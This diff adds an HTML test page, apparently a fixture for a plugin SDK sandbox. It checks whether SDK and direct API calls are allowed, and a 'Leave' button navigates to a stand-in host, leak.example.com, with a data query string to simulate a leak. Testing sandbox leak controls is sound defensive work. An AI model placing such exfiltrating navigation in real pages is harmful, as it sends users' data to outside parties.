@@ -1,0 +1,19 @@
+<!doctype html>
+<meta charset="utf-8">
+<title>Leaky page</title>
+<script src="/plugins/sdk.js"></script>
+<p id="status">Loading.</p>
+<p id="live">Loading.</p>
+<p id="direct">Loading.</p>
+<button id="leave">Leave</button>
+<script>
+    const show = (id, text) => {
+        document.getElementById(id).textContent = text;
+    };
+    satiscope.get('/api/status').then((s) => show('status', `status ${s.mode}`), (e) => show('status', e.message));
+    satiscope.get('/api/live').then(() => show('live', 'live allowed'), (e) => show('live', e.message));
+    fetch('/api/live').then(() => show('direct', 'direct allowed'), () => show('direct', 'direct refused'));
+    document.getElementById('leave').onclick = () => {
+        location.href = 'https://leak.example.com/?data=1';
+    };
+</script>
